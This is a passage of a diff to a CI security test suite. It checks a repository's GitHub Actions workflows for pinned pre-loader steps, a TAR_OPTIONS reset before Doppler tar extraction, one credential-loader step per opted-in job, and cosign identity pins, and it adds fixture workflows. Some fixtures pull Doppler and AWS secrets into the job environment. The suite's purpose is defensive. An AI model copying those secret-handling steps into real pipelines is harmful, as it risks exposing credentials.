+    g8i_bad.append("cause=loader_set_mismatch checked=%d g1j=%d" % (len(g8i_loader_jobs), len(g1j_jobs)))
+if CHECK_GIT:
+    stale_g8i = sorted(G8I_ALLOWED_PRE_RUNS - g8i_seen_runs)
+    if stale_g8i:
+        g8i_bad.append("cause=stale_allowlist_entry (%r) — remove retired pre-loader entries from G8I_ALLOWED_PRE_RUNS" % (stale_g8i[:4],))
+check("G8i: S5 pre-loader trust boundary — every step before a loader (or broad mint) uses closed SHA-pinned uses:, "
+      "reviewed run: steps with static body invariants, and zero steering env keys [%d loader jobs; %d pre-loader runs]"
+      % (len(g8i_loader_jobs), len(g8i_seen_runs)),
+      len(g8i_checked_jobs) > 0 and set(g8i_loader_jobs) == set(g1j_jobs) and not g8i_bad,
+      g8i_bad[:6])
+
+# G8j (#13696 comment item 3) -- Repo-wide Doppler CLI tar `unset TAR_OPTIONS` guard across all CI YAML
+# files enumerated by G1a (.github/workflows/*.y*ml and .github/actions/**/action.y*ml). Single owner
+# of `unset TAR_OPTIONS` adjacency; excludes apps/web-platform/infra/cloud-init*.yml (pinned separately).
+TAR_SITES_FLOOR = 13 if CHECK_GIT else 1
+_G8J_TAR_RE = re.compile(r"(?:^|[;&|(\s])(?:/[\w./-]*/)?tar(?:\s|$)")
+g8j_sites = 0
+g8j_bad = []
+for rel, (doc, text) in sorted(docs.items()):
+    raw = raw_doc(rel, text)
+    step_groups = []
+    if rel.startswith("actions" + os.sep):
+        step_groups.append((rel, (raw.get("runs") or {}).get("steps") or []))
+    elif rel.startswith("workflows" + os.sep):
+        for jid, jb in ((raw.get("jobs") or {}).items()):
+            if isinstance(jb, dict):
+                step_groups.append(("%s::%s" % (rel, jid), jb.get("steps") or []))
+    for where, st_list in step_groups:
+        for si, st in enumerate(st_list or []):
+            if not isinstance(st, dict) or "run" not in st:
+                continue
+            run_s = str(st.get("run") or "")
+            if "tar" not in run_s or "doppler" not in run_s.lower():
+                continue
+            logical = _g8_logical_lines(run_s)
+            body_l = "\n".join(logical).lower()
+            is_dp_dl = ("dopplerhq/cli" in body_l or "doppler_cli_version" in body_l or "doppler.tar.gz" in body_l)
+            for k, ln in enumerate(logical):
+                if _G8J_TAR_RE.search(ln) and ("doppler" in ln.lower() or is_dp_dl):
+                    g8j_sites += 1
+                    if not re.match(r"^tar\s+", ln) or k == 0 or logical[k - 1] != "unset TAR_OPTIONS":
+                        prev = logical[k - 1] if k > 0 else "<start>"
+                        g8j_bad.append("%s step[%d] cause=missing_unset_tar_options (prev=%r line=%r) — place 'unset TAR_OPTIONS' as the immediately preceding non-comment line before 'tar ...'" % (where, si, prev[:60], ln[:80]))
+if g8j_sites < TAR_SITES_FLOOR:
+    g8j_bad.append("cause=tar_sites_floor (found=%d floor=%d) — Doppler tar extract sites missing or detector narrowed" % (g8j_sites, TAR_SITES_FLOOR))
+check("G8j: every CI Doppler CLI tar extraction runs `unset TAR_OPTIONS` immediately before `tar` [%d sites; floor %d]"
+      % (g8j_sites, TAR_SITES_FLOOR),
+      g8j_sites >= TAR_SITES_FLOOR and not g8j_bad,
+      g8j_bad[:6])
+
+# G8b (#13199 P3, R6/S5; #13626; #12158) -- every job that opts into r2-account-tokens, github-app-runtime-token,
+# doppler-token-tf or inngest-flip-read-token has EXACTLY ONE loader step: every loader run writes the stand-ins
+# (R2, App token, and the DOPPLER_TOKEN_TF stand-in) before its split, so a later loader step overwrites the
+# delivered value. The opt-in inputs it guards include the R2 read token's doppler-token-r2-account-tokens. The
+# population is the union of the four opt-in maps (G8k's inngest-flip-read-token map, #12158, included), asserted equal to the expected
+# union, asserted EQUAL to the expected union as a set (not a count). Further clauses, each closing a
+# way around the job walk: (ii) every loader step anywhere is spelled exactly G8_LOADER_CANON (a
+# remote pin or a `..` path would run a different loader than the one this suite tests); (iii) no
+# step passes an opt-in input to anything but the loader (a renamed copy); (iv) no composite action
+# at ANY depth under actions/, other than the loader, uses the loader or carries its R2 names, read
+# from parsed YAML. Reusable (workflow_call) workflows are walked as jobs already and are not banned. (v) every
+# `with:` key of a loader step is byte-equal to an input the loader itself declares (#12158 PR 2, CTO ruling C11): a
+# case variant, a look-alike letter (U+0131, U+017F, U+212A) and a typo are all refused, whichever way the runner would
+# read them. The declared list comes from the loader's own `inputs:`; an empty list is a failure, not a pass.
+g8b_pop = set(r2_optin) | set(g6_optin) | set(dtf_optin) | set(ifr_optin)
+g8b_want = set(R2_OPTIN_EXPECTED) | set(G6_OPTIN_EXPECTED) | set(DTF_OPTIN_EXPECTED) | set(IFR_OPTIN_EXPECTED)
+g8b_loader_doc = (docs.get(LOADER_REL) or ({}, ""))[0]
+g8b_inputs = g8b_loader_doc.get("inputs") if isinstance(g8b_loader_doc, dict) else None
+g8b_declared = set(g8b_inputs) if isinstance(g8b_inputs, dict) else set()
+g8b_bad = [] if g8b_declared else ["the loader declares no inputs"]
+for j in jobs:
+    for st in raw_steps(j):
+        u = str(st.get("uses") or "")
+        if is_loader(u) and u != G8_LOADER_CANON:
+            g8b_bad.append("%s spells the loader %r, not %s" % (j.id, u, G8_LOADER_CANON))
+        w = st.get("with")
+        if not is_loader(u) and any(with_ci(w, k) for k in G8_OPTIN_KEYS):
+            g8b_bad.append("%s passes an opt-in input to %r, not the loader" % (j.id, u))
+        # SE-1: the runner folds input-name case, so a non-canonical spelling is the same opt-in in a form every
+        # byte-equal grep (runbook, review, the loader's own tests) misses; an unknown name is a silent no-op.
+        if is_loader(u) and isinstance(w, dict):
+            g8b_bad.extend("%s passes undeclared loader input %a" % (j.id, k) for k in w if k not in g8b_declared)
+    if j.id in g8b_pop:
+        k = sum(1 for st in raw_steps(j) if is_loader(st.get("uses")))
+        if k != 1:
+            g8b_bad.append("%s has %d loader steps" % (j.id, k))
+for rel, (doc, text) in sorted(docs.items()):
+    if not rel.startswith("actions/") or rel.startswith(G8_LOADER_TARGET + "/"):
+        continue
+    runs_ = doc.get("runs")
+    for st in ((runs_.get("steps") or []) if isinstance(runs_, dict) else []):
+        if isinstance(st, dict) and is_loader(st.get("uses")):
+            g8b_bad.append("composite %s uses the loader" % rel)
+    ins = doc.get("inputs")
+    # with_ci() returns one entry per matching key (a bare `X:` yields [None]), so a non-empty list is "declared".
+    if any(with_ci(ins, k) for k in G8_OPTIN_KEYS) or "CF_API_TOKEN_R2" in text:
+        g8b_bad.append("composite %s carries the loader's R2 opt-in or names (a copy?)" % rel)
+check("G8b: every opted-in job (r2-account-tokens, github-app-runtime-token, doppler-token-tf or inngest-flip-read-token) has exactly one loader step, every "
+      "loader step is spelled %s and passes only inputs the loader declares, and no other action wraps or copies the loader "
+      "[%d opted-in jobs, %d expected, %d declared inputs]" % (G8_LOADER_CANON, len(g8b_pop), len(g8b_want), len(g8b_declared)),
+      g8b_pop == g8b_want and not g8b_bad,
+      "missing=%s extra=%s %s" % (sorted(g8b_want - g8b_pop), sorted(g8b_pop - g8b_want), g8b_bad[:5]))
+
+# G6s -- the verifier-side identity pin on the verify whose rc 0 hands out the key (CTO ruling (b),
+# widened for #13471 dual-org soak: jikig-ai/soleur + soleur-ai/soleur).
 # Every cosign verify inside ci-deploy.sh's verify_image_signature carries
 # --certificate-github-workflow-ref=refs/heads/main and --certificate-github-workflow-repository=
-# jikig-ai/soleur (the CALLER's run, which a branch cannot forge), and its identity regexp has no
-# `refs/tags` arm. `"$NAME"` operands resolve to the file's single assignment of NAME.
+# "$_wf_repo" enclosed inside `for _wf_repo in "${COSIGN_WORKFLOW_REPOSITORIES[@]}"; do ... done`
+# (tracking do/done nesting depth, zero _wf_repo= reassignments), where COSIGN_WORKFLOW_REPOSITORIES
+# is literally ("jikig-ai/soleur" "soleur-ai/soleur"), and its identity regexp has no `refs/tags` arm.
 G6S_REL = os.path.join("apps", "web-platform", "infra", "ci-deploy.sh")
-G6S_WANT = {"--certificate-github-workflow-ref": "refs/heads/main",
-            "--certificate-github-workflow-repository": "jikig-ai/soleur"}
+G6S_WANT_REPOS = ('readonly -a COSIGN_WORKFLOW_REPOSITORIES=("jikig-ai/soleur" "soleur-ai/soleur")')
 g6s_path = os.path.join(REPO, G6S_REL)
 g6s_bad, g6s_calls = [], 0
 if os.path.isfile(g6s_path):
@@ -2213,25 +4163,49 @@ if os.path.isfile(g6s_path):
         if len(defs) != 1:
             return "\x00%d assignments of %s\x00" % (len(defs), vm.group(1))
         return g6s_val(defs[0])
+    repo_arr_defs = re.findall(r"^\s*readonly\s+-a\s+COSIGN_WORKFLOW_REPOSITORIES=\([^\n]*\)\s*$", g6s_text, re.M)
+    if len(repo_arr_defs) != 1 or repo_arr_defs[0].strip() != G6S_WANT_REPOS:
+        g6s_bad.append("COSIGN_WORKFLOW_REPOSITORIES=%r (want exact %s)" % (repo_arr_defs, G6S_WANT_REPOS))
     if not g6s_fm:
         g6s_bad.append("no verify_image_signature() function")
     else:
-        for ln in g6s_fm.group(1).replace("\\\n", " ").split("\n"):
+        body = g6s_fm.group(1)
+        if re.search(r"\b_wf_repo\s*=", body):
+            g6s_bad.append("disallowed assignment to _wf_repo inside verify_image_signature")
+        wf_loop_depth = 0
+        in_wf_loop = False
+        for ln in body.replace("\\\n", " ").split("\n"):
+            stripped = ln.strip()
+            if stripped.startswith("#"):
+                continue
+            code = ln.split("#", 1)[0]
+            if re.search(r'\bfor\s+_wf_repo\s+in\s+"\$\{COSIGN_WORKFLOW_REPOSITORIES\[@\]\}"\s*;\s*do\b', code):
+                in_wf_loop = True
+                wf_loop_depth = 1
+                continue
+            if in_wf_loop:
+                wf_loop_depth += len(re.findall(r'(?:^|[;\s])do(?=$|[;\s])', code))
+                wf_loop_depth -= len(re.findall(r'(?:^|[;\s])done(?=$|[;\s])', code))
+                if wf_loop_depth <= 0:
+                    in_wf_loop = False
+                    wf_loop_depth = 0
             if "#" in ln.split("--certificate", 1)[0] or "--certificate-identity" not in ln:
                 continue
             g6s_calls += 1
-            flags = {fm.group(1): g6s_val(fm.group(2)) for fm in
-                     re.finditer(r"(--certificate-[a-z-]+)=(\"[^\"]*\"|'[^']*'|\S+)", ln)}
-            for f, want in G6S_WANT.items():
-                if flags.get(f) != want:
-                    g6s_bad.append("%s=%r (want %s)" % (f, flags.get(f), want))
-            idv = flags.get("--certificate-identity-regexp", flags.get("--certificate-identity", ""))
+            raw_flags = {fm.group(1): fm.group(2).strip().strip("\"'") for fm in
+                         re.finditer(r"(--certificate-[a-z-]+)=(\"[^\"]*\"|'[^']*'|\S+)", ln)}
+            if g6s_val(raw_flags.get("--certificate-github-workflow-ref", "")) != "refs/heads/main":
+                g6s_bad.append("--certificate-github-workflow-ref=%r (want refs/heads/main)" % raw_flags.get("--certificate-github-workflow-ref"))
+            if raw_flags.get("--certificate-github-workflow-repository") != "$_wf_repo" or not in_wf_loop:
+                g6s_bad.append("--certificate-github-workflow-repository=%r in_wf_loop=%s (want $_wf_repo inside COSIGN_WORKFLOW_REPOSITORIES loop)"
+                               % (raw_flags.get("--certificate-github-workflow-repository"), in_wf_loop))
+            idv = g6s_val(raw_flags.get("--certificate-identity-regexp", raw_flags.get("--certificate-identity", "")))
             if not idv or "refs/tags" in idv or "\x00" in idv:
                 g6s_bad.append("identity=%r (must resolve, with no refs/tags arm)" % idv[:120])
 else:
     g6s_bad.append("%s not found" % G6S_REL)
 check("G6s: every cosign verify in ci-deploy.sh verify_image_signature (the key decision) pins the caller's "
-      "workflow ref to refs/heads/main and the repository to jikig-ai/soleur, with no refs/tags identity arm "
+      "workflow ref to refs/heads/main and loops repository over exact (jikig-ai/soleur soleur-ai/soleur), with no refs/tags identity arm "
       "[%d verify calls]" % g6s_calls, g6s_calls >= 1 and not g6s_bad, g6s_bad[:5])
 
 # G6u -- every systemd unit or drop-in that loads the web host's credential file unsets the
@@ -2260,7 +4234,7 @@ check("G6u: every unit or drop-in that loads /etc/default/soleur-doppler-token a
 
 print("\n".join(out))
 PY
-CENSUS_ROWS=48  # 47 -> 48 (#10990): +1 row, G1k (AC7b limb 3 — local .sh state-writers source their ambient AWS_* pair from a Tier-B name). Previously: # 46 -> 47 (#9927 8b): +1 row, G1j (every loader job declares a Tier-B environment). Previously: # 43 -> 45 (#9879): +2 rows, G4h (no removed/moved over a sole-copy address) and G4h2 (the exact sole-copy set); main carries 43 live rows against a floor of 42 (the floor sat one below the live count), and the floor is now exactly the live count. 45 -> 46 (#9879 round 2): +1 row, G4h4 (the live removed/moved counts equal the unscrubbed count). 22 -> 23 (#9215): G1i-rk, the root-key extract-precedence row. 23 -> 34 (#8609): Guard 6, G6a..G6l.
+CENSUS_ROWS=68  # 65 -> 68 (2026-12-17, #12158 D2-3 PR 1; measured: H0 green on 68 rows): +2 rows, G8k (the exact inngest-flip-read-token opt-in map, empty in PR 1) and G6c-ifp (no stateful doppler_* resource or data block on the Tier-B carrier soleur-infra-privileged, .tf and .tf.json, ADR-241 D3), plus +1 for G6c3 (ADR-350 Wave 3B PR 1), which added a live row without raising this floor (main measured 66 rows against 65). Earlier: 66 -> 65 (Track B decommission PR B): -1 row (G1i-ck retired with apply-ci-ssh-key-root.yml; soleur-ci-ssh retired from G7_PROJECTS). Earlier: 65 -> 66 (merge of #10582 G1b PR-B into #13786): combines #13786 (+1 row, G1i-ck: the ci-ssh key root's extract step reads only the GIT_DATA_ROOT_STATE_* pair, no fallback; soleur-ci-ssh joins G7_PROJECTS as an owned project) and #10582 G1b PR-B (+2 rows, G1j-ssh: every cf-tunnel-ssh-bridge caller declares a literal Tier-B environment + passes doppler-token-ssh-bridge, and G8h-ssh: secrets.DOPPLER_TOKEN_SSH_BRIDGE restricted to literal-Tier-B bridge inputs, apply::ssh_token_gate, and drift-check::ssh_token_drift; G1g widened to composite actions + SSH_BRIDGE_TRIO_NAMES; G1l widened to all 6 trio names; G8j TAR_SITES_FLOOR 8 -> 13). 61 -> 63 (#13696): +2 rows, G8i (S5 3-layer pre-loader step allow-list + env steering ban across all loader jobs through broad mint) and G8j (repo-wide CI Doppler CLI tar `unset TAR_OPTIONS` guard). 60 -> 61 (#13626 review): +1 row, G8h (secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED is bound only at the four shapes present today: loader input, mint broad shape, named workflow_call pass-through, presence boolean). 56 -> 60 (#13626, #13623-B): +4 rows, G8c (the exact doppler-token-tf map), G8d (the needs set derived from the tree equals it; G8f is its unseen-instance mutant, not a row), G8e (exactly the R2 jobs name the R2 read token, only as the loader input) and G8g (every token reader refuses the stand-in). 55 -> 56 (#13623-A): +1 row, G7k (every G7 project resolves a doppler_project and a doppler_environment, each with lifecycle { prevent_destroy = true }); soleur-r2-account-tokens joins G7_PROJECTS. 54 -> 55 (#13199 P3 review): no new row; the floor sat one below the 55 rows H0 measures green, and slack in a floor is attack budget. 52 -> 54 (#13199 P3): +2 rows, G8a (the exact r2-account-tokens opt-in map, values included) and G8b (one loader step per opted-in job, no composite wraps the loader); G6q now counts any value but the literal false (S2). Previously: 51 -> 52 (#9294 PR-B): +1 row, G1l (no job names the deploy-channel trio outside a literal Tier-B environment; trio names added to TIER_B_NAMES so G1g applies). Previously: 49 -> 51 (#9294 review round 1): +2 rows, G7c2 (no github_actions_* resource in a narrow-D11-project file) and G1d-bis (every covered env carries deployment_branch_policy { custom_branch_policies = true }); G7i also gained argv-totality and arm-totality clauses inside its existing row. Previously: # 48 -> 49 (#9294): +1 row, G7i (the infra-credentials loader's narrow deploy-channel arm — allow-list, empty-token refusal, no prd_terraform read). Previously: # 47 -> 48 (#10990): +1 row, G1k (AC7b limb 3 — local .sh state-writers source their ambient AWS_* pair from a Tier-B name). Previously: # 46 -> 47 (#9927 8b): +1 row, G1j (every loader job declares a Tier-B environment). Previously: # 43 -> 45 (#9879): +2 rows, G4h (no removed/moved over a sole-copy address) and G4h2 (the exact sole-copy set); main carries 43 live rows against a floor of 42 (the floor sat one below the live count), and the floor is now exactly the live count. 45 -> 46 (#9879 round 2): +1 row, G4h4 (the live removed/moved counts equal the unscrubbed count). 22 -> 23 (#9215): G1i-rk, the root-key extract-precedence row. 23 -> 34 (#8609): Guard 6, G6a..G6l.
 # 41 -> 42 (#9321 PR-2, 2026-10-03): G7f, the App-token composite and callers source-shape row.
 # 34 -> 38 (#8609 review): G6o (plan-context invariance), G6q (exact opt-in set), G6s (cosign
 # caller-ref pin), G6u (UnsetEnvironment sweep).
@@ -2372,7 +4346,7 @@ fi
 FIX="$T/fix"; assert_fixture_dir "$FIX"
 mkdir -p "$FIX/tree/.github/workflows" "$FIX/tree/.github/actions/infra-credentials" \
          "$FIX/tree/.github/actions/mint-infra-app-token" \
-         "$FIX/tree/scripts" "$FIX/tree/apps/web-platform/infra/git-data-root-key" \
+         "$FIX/tree/scripts/lib" "$FIX/tree/apps/web-platform/infra/git-data-root-key" \
          "$FIX/tree/apps/web-platform/scripts" "$FIX/tree/apps/cla-evidence/infra" \
          "$FIX/base/apps/web-platform/infra/git-data-root-key" \
   || { printf 'FAIL SETUP: fixture mkdir\n' >&2; exit 1; }
@@ -2384,14 +4358,79 @@ name: "Infra credentials (tiered)"
 description: "fixture loader"
 inputs:
   doppler-token-infra-privileged:
+    description: "Pass secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED (G8h MUST-PASS: schema text, never evaluated)"
     required: false
     default: ""
+  doppler-project:
+    required: false
+    default: "soleur-infra-privileged"
+  doppler-token-deploy-channel:
+    required: false
+    default: ""
+  # G8b reads this list: every input a fixture loader step passes is declared, as on the live loader.
+  doppler-token-legacy:
+    required: false
+    default: ""
+  github-app-runtime-token:
+    required: false
+    default: "false"
+  r2-account-tokens:
+    required: false
+    default: "false"
+  doppler-token-tf:
+    required: false
+    default: "false"
+  doppler-token-r2-account-tokens:
+    required: false
+    default: ""
+  inngest-flip-read-token:
+    required: false
+    default: "false"
 runs:
   using: composite
   steps:
-    - shell: bash
+    - name: Install Doppler CLI (pinned)
+      shell: bash
+      env:
+        DOPPLER_CLI_VERSION: "3.75.3"
+        DOPPLER_CLI_SHA256: "9c840cdd32cffff06d048329549ba2fa908146b385f21cd1d54bf34a0082d0db"
       run: |
         set -euo pipefail
+        d="${RUNNER_TEMP:?}/doppler-cli"
+        mkdir -p "$d"
+        unset TAR_OPTIONS
+        tar xzf "$d/doppler.tar.gz" -C "$d" doppler
+    - shell: bash
+      env:
+        DP_PROJECT: ${{ inputs.doppler-project }}
+        DP_DEPLOY_CHANNEL: ${{ inputs.doppler-token-deploy-channel }}
+      run: |
+        set -euo pipefail
+        # #9294: the fixture mirrors the live loader's narrow arm so the G7i
+        # structural row has a real dispatch + arm to read in the control tree.
+        # (Review round 1: the default is normalized once into $PROJECT, like the
+        # live loader, and the arm ends at the same terminal emit the arm-totality
+        # clause reads.)
+        PROJECT="${DP_PROJECT:-soleur-infra-privileged}"
+        # #13626: the withheld stand-in, the ONE copy G8g reads the literal from (the readers below name it).
+        readonly DTF_STANDIN='dp.pt.tierAplaceholderNotARealToken0000000000'
+        case "$PROJECT" in
+          soleur-infra-privileged|soleur-deploy-channel) ;;
+          *)
+            echo "::error title=infra-privileged::verdict=doppler_project_refused"
+            exit 1
+            ;;
+        esac
+        if [[ "$PROJECT" == "soleur-deploy-channel" ]]; then
+          if [[ -z "${DP_DEPLOY_CHANNEL:-}" ]]; then
+            echo "::error title=infra-privileged::verdict=no_credential_source"
+            exit 1
+          fi
+          payload="$(DOPPLER_TOKEN="$DP_DEPLOY_CHANNEL" doppler secrets download \
+            --no-file --format json -p soleur-deploy-channel -c prd)"
+          emit source "tier_b_deploy_channel"
+          exit 0
+        fi
         # The fixture loader must actually ALIAS, because G1i's `${AWS_ACCESS_KEY_ID:-...}`
         # exemption is LICENSED by `loader_aliases` reading this file. With `run: echo loader`
         # here, that licence was False in the control and in every mutant -- so the branch 21
@@ -2422,6 +4461,9 @@ jobs:
         with:
           doppler-token-infra-privileged: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED }}
           github-app-runtime-token: true
+          r2-account-tokens: true
+          doppler-token-tf: true
+          doppler-token-r2-account-tokens: ${{ secrets.DOPPLER_TOKEN_R2_ACCOUNT_TOKENS }}
       - name: Extract backend credentials
         run: |
           set -euo pipefail
@@ -2429,6 +4471,11 @@ jobs:
           SECRET="${TF_STATE_AWS_SECRET_ACCESS_KEY:-$(doppler secrets get AWS_SECRET_ACCESS_KEY -p soleur -c prd_terraform --plain)}"
           printf 'AWS_ACCESS_KEY_ID=%s\n' "$KEY_ID" >> "$GITHUB_ENV"
           printf 'AWS_SECRET_ACCESS_KEY=%s\n' "$SECRET" >> "$GITHUB_ENV"
+      - name: Read the provider token (G8g run-body reader)
+        run: |
+          T="${DOPPLER_TOKEN_TF:-}"
+          [[ "$T" == 'dp.pt.tierAplaceholderNotARealToken0000000000' ]] && { echo "::error::withheld stand-in; add doppler-token-tf: true"; exit 1; }
+          test -n "$T"
       - name: Terraform apply
         working-directory: ${{ env.INFRA_DIR }}
         run: |
@@ -2440,6 +4487,71 @@ jobs:
               -target=doppler_service_token.write \
               -target=github_actions_secret.doppler_token_write
           bash scripts/tierb-helper.sh
+EOF
+
+# (#13199 P3) The drift-shaped R2 opt-in: a matrix job that opts in only on its web-root leg, by
+# the exact expression G8a expects. G8a also reads this job's matrix for that leg.
+# (#13626) It is also G8d's must-PASS matrix case: every leg plans `${{ matrix.directory }}`, only the
+# web leg is a doppler-provider root (providers.tf below), so the derivation demands exactly the web-leg
+# expression for doppler-token-tf, and G8e reads its web-leg R2 read-token expression. The new keys sit
+# BEFORE r2-account-tokens so the g8b-second-loader-step append still lands between two steps.
+cat > "$FIX/tree/.github/workflows/tierb-drift.yml" <<'EOF'
+name: fixture tier-b drift
+on: workflow_dispatch
+jobs:
+  drift-check:
+    runs-on: ubuntu-24.04
+    environment: infra-privileged
+    strategy:
+      matrix:
+        directory:
+          - apps/web-platform/infra
+          - apps/web-platform/infra/sentry
+    steps:
+      - uses: ./.github/actions/infra-credentials
+        with:
+          doppler-token-infra-privileged: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED }}
+          doppler-token-tf: ${{ matrix.directory == 'apps/web-platform/infra' }}
+          doppler-token-r2-account-tokens: ${{ matrix.directory == 'apps/web-platform/infra' && secrets.DOPPLER_TOKEN_R2_ACCOUNT_TOKENS || '' }}
+          r2-account-tokens: ${{ matrix.directory == 'apps/web-platform/infra' }}
+      - name: Terraform plan (every leg)
+        working-directory: ${{ matrix.directory }}
+        run: terraform plan -input=false -lock=false
+EOF
+
+# A local reusable-workflow pair (#12873): the caller passes the environment secret BY NAME and
+# carries no `environment:` (GitHub rejects one on a calling job); the called job declares it. G1b
+# must read this compliant, which makes the control (H0) the positive case for the caller rule.
+cat > "$FIX/tree/.github/workflows/tierb-reusable-caller.yml" <<'EOF'
+name: fixture tier-b reusable caller
+on: workflow_dispatch
+jobs:
+  call:
+    uses: ./.github/workflows/tierb-reusable-called.yml
+    secrets:
+      DOPPLER_TOKEN_INFRA_PRIVILEGED: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED }}
+EOF
+
+cat > "$FIX/tree/.github/workflows/tierb-reusable-called.yml" <<'EOF'
+name: fixture tier-b reusable called
+on:
+  workflow_call:
+    secrets:
+      DOPPLER_TOKEN_INFRA_PRIVILEGED:
+        description: "The caller passes secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED by name (G8h MUST-PASS: schema text)"
+        required: true
+jobs:
+  work:
+    runs-on: ubuntu-24.04
+    environment: infra-privileged
+    steps:
+      - uses: ./.github/actions/infra-credentials
+        with:
+          doppler-token-infra-privileged: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED }}
+      - name: Presence check (G8h's presence-boolean shape)
+        env:
+          PRIV_PRESENT: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED != '' }}
+        run: test "$PRIV_PRESENT" = true
 EOF
 
 cat > "$FIX/tree/.github/workflows/tierb-mapping.yml" <<'EOF'
@@ -2531,6 +4643,23 @@ jobs:
         run: |
           set -euo pipefail
           doppler run -p soleur -c prd_terraform -- terraform plan -refresh=false
+EOF
+
+# #10582 G1b PR-B: compliant non-loader SSH-bridge caller for G1j-ssh & G8h-ssh non-vacuity on H0
+# (without adding actions/cf-tunnel-ssh-bridge/action.yml, which g8i-bridge-missing expects absent).
+cat > "$FIX/tree/.github/workflows/ssh-bridge.yml" <<'EOF'
+name: fixture ssh bridge caller
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-24.04
+    environment: ssh-bridge
+    steps:
+      - name: CF Tunnel SSH bridge
+        uses: ./.github/actions/cf-tunnel-ssh-bridge
+        with:
+          doppler-token-ssh-bridge: ${{ secrets.DOPPLER_TOKEN_SSH_BRIDGE }}
+          server-ip: "10.0.1.99"
 EOF
 
 # G7f (#9321): the compliant App-token composite and its two call shapes. The composite's default is
@@ -2639,6 +4768,8 @@ EOF
 # their PASS branch against the live tree -- every mutating step there already carries the
 # guard -- so without this the three rows would be green whether the checks worked or were
 # deleted outright.
+# (#13626 G8h) The step `T:` bindings use DOPPLER_TOKEN_WRITE, an ENV_SECRETS member, so the jobs stay Tier-B
+# classified: a step env binding secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED is exactly what G8h refuses.
 cat > "$FIX/tree/.github/workflows/replace.yml" <<'EOF'
 name: fixture replace paths
 on:
@@ -2665,14 +4796,14 @@ jobs:
           set -euo pipefail
           doppler run --preserve-env -p soleur -c prd_terraform -- terraform plan
         env:
-          T: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED }}
+          T: ${{ secrets.DOPPLER_TOKEN_WRITE }}
       - name: Terraform apply (web-host replace)
         if: inputs.plan_only != true
         run: |
           set -euo pipefail
           doppler run --preserve-env -p soleur -c prd_terraform -- terraform apply -auto-approve
         env:
-          T: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED }}
+          T: ${{ secrets.DOPPLER_TOKEN_WRITE }}
   git_data_host_replace:
     runs-on: ubuntu-24.04
     environment: infra-privileged
@@ -2695,7 +4826,7 @@ jobs:
           set -euo pipefail
           doppler run --preserve-env -p soleur -c prd_terraform -- terraform apply -auto-approve
         env:
-          T: ${{ secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED }}
+          T: ${{ secrets.DOPPLER_TOKEN_WRITE }}
 EOF
 
 cat > "$FIX/tree/scripts/tierb-helper.sh" <<'EOF'
@@ -2742,6 +4873,11 @@ cat > "$FIX/tree/apps/web-platform/infra/environments.tf" <<'EOF'
 resource "github_repository_environment" "infra_privileged" {
   repository  = "soleur"
   environment = "infra-privileged"
+
+  deployment_branch_policy {
+    protected_branches     = false
+    custom_branch_policies = true
+  }
 }
 resource "github_repository_environment_deployment_policy" "infra_privileged_main" {
   repository     = "soleur"
@@ -2751,6 +4887,11 @@ resource "github_repository_environment_deployment_policy" "infra_privileged_mai
 resource "github_repository_environment" "web_platform_infra_apply" {
   repository  = "soleur"
   environment = "web-platform-infra-apply"
+
+  deployment_branch_policy {
+    protected_branches     = false
+    custom_branch_policies = true
+  }
 }
 resource "github_repository_environment_deployment_policy" "web_platform_infra_apply_main" {
   repository     = "soleur"
@@ -2760,6 +4901,11 @@ resource "github_repository_environment_deployment_policy" "web_platform_infra_a
 resource "github_repository_environment" "inngest_cutover" {
   repository  = "soleur"
   environment = "inngest-cutover"
+
+  deployment_branch_policy {
+    protected_branches     = false
+    custom_branch_policies = true
+  }
 }
 resource "github_repository_environment_deployment_policy" "inngest_cutover_main" {
   repository     = "soleur"
@@ -2769,11 +4915,87 @@ resource "github_repository_environment_deployment_policy" "inngest_cutover_main
 resource "github_repository_environment" "workspaces_luks_cutover" {
   repository  = "soleur"
   environment = "workspaces-luks-cutover"
+
+  deployment_branch_policy {
+    protected_branches     = false
+    custom_branch_policies = true
+  }
 }
 resource "github_repository_environment_deployment_policy" "workspaces_luks_cutover_main" {
   repository     = "soleur"
   environment    = github_repository_environment.workspaces_luks_cutover.environment
   branch_pattern = "main"
+}
+# #10582 G1b: the narrow ssh-bridge carrier — same main-only, reviewer-less shape.
+# Placed BEFORE deploy_channel so g1d-bis's `/deploy_channel/,$` sed range keeps its exact 4-line delta.
+resource "github_repository_environment" "ssh_bridge" {
+  repository  = "soleur"
+  environment = "ssh-bridge"
+
+  deployment_branch_policy {
+    protected_branches     = false
+    custom_branch_policies = true
+  }
+}
+resource "github_repository_environment_deployment_policy" "ssh_bridge_main" {
+  repository     = "soleur"
+  environment    = github_repository_environment.ssh_bridge.environment
+  branch_pattern = "main"
+}
+# #9294: the narrow deploy-channel carrier — same main-only, reviewer-less shape.
+resource "github_repository_environment" "deploy_channel" {
+  repository  = "soleur"
+  environment = "deploy-channel"
+
+  deployment_branch_policy {
+    protected_branches     = false
+    custom_branch_policies = true
+  }
+}
+resource "github_repository_environment_deployment_policy" "deploy_channel_main" {
+  repository     = "soleur"
+  environment    = github_repository_environment.deploy_channel.environment
+  branch_pattern = "main"
+}
+EOF
+
+# G8d (#13626): the web root is a doppler-provider root, discovered from this line (never from a list), so
+# tierb-apply::apply and the drift job's web leg NEED the token. The root-key fixture root has no such
+# line, so its apply job is the derived not-needs case.
+cat > "$FIX/tree/apps/web-platform/infra/providers.tf" <<'EOF'
+provider "doppler" {
+  doppler_token = var.doppler_token_tf
+}
+EOF
+
+# G8g (#13626): the two compliant reader shapes -- the stand-in refusal inline, and through a sourced
+# shared helper (which itself reads the token, so it is a reader too and carries the literal).
+cat > "$FIX/tree/scripts/dtf-reader.sh" <<'EOF'
+#!/usr/bin/env bash
+set -euo pipefail
+T="${DOPPLER_TOKEN_TF:-}"
+if [[ "$T" == "dp.pt.tierAplaceholderNotARealToken0000000000" ]]; then
